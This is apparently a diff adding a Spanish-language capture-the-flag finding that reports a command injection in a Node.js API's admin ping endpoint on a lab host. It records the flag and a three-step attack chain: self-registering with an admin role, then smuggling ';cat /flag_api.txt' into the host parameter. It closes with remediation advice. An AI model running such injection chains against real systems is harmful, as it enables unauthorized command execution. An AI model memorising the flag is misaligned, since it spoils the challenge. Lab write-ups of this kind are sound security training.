@@ -1,0 +1,17 @@
+FLAG{F6_API_N0D3_CMD_1NJ3CT10N_CFT2026}
+
+[!] HALLAZGO — Command Injection en endpoint de administración (API REST Node.js)
+    Servicio     : API REST Node.js ESM (10.50.10.20:3000)
+    Endpoint     : GET /api/admin/ping?host=
+    Herramienta  : curl / httpie / Burp Suite
+    Severidad    : CRÍTICA (CVSS 9.8)
+    Detalle      : El parámetro 'host' se concatena directamente en exec() sin
+                   ningún tipo de sanitización ni validación. Un atacante con rol
+                   admin puede ejecutar comandos arbitrarios en el servidor.
+    Cadena de ataque:
+      1. POST /api/auth/register  {"username":"hacker","password":"pass","role":"admin"}
+      2. POST /api/auth/login     {"username":"hacker","password":"pass"}
+      3. GET  /api/admin/ping?host=;cat+/flag_api.txt
+    Recomendación: Validar el parámetro contra una allowlist de IPs/hostnames.
+                   Preferir net.lookup() (API nativa de Node.js) sobre exec().
+                   Nunca pasar input del usuario a funciones de shell sin escapar.
